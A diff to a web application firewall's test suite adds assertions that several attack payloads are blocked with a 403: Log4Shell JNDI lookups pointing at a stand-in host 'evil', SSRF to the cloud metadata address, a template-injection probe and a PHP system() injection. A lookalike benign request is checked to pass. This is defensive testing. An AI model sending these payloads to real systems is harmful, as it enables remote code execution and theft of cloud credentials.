@@ -132,6 +132,11 @@ async def test_waf_monitor_then_block(L, admin):
     assert ok.status_code == 200 and ok.headers["x-aegis-waf"] == "passed"
     ev = (await admin.get("/api/events?kind=waf")).json()["events"]
     assert any(e["attack"] == "T1190" for e in ev)
+    # newer attack classes: Log4Shell (incl. nested lookups), SSRF to cloud metadata, SSTI, PHP/XXE injection
+    for q in ("?x=%24%7Bjndi%3Aldap%3A%2F%2Fevil%2Fa%7D", "?x=%24%7B%24%7Blower%3Aj%7Dndi%3Aldap%3A%2F%2Fx%7D",
+              "?u=http%3A%2F%2F169.254.169.254%2Flatest%2F", "?n=%7B%7B7*7%7D%7D", "?c=%3C%3Fphp%20system(1)%3B"):
+        assert (await admin.get(app["public_path"] + q)).status_code == 403, q
+    assert (await admin.get(app["public_path"] + "products?id=2&q=price%20%24%7Bamount%7D")).status_code == 200
 
 
 async def test_ip_block_is_shared_by_all_gateways(L, admin):
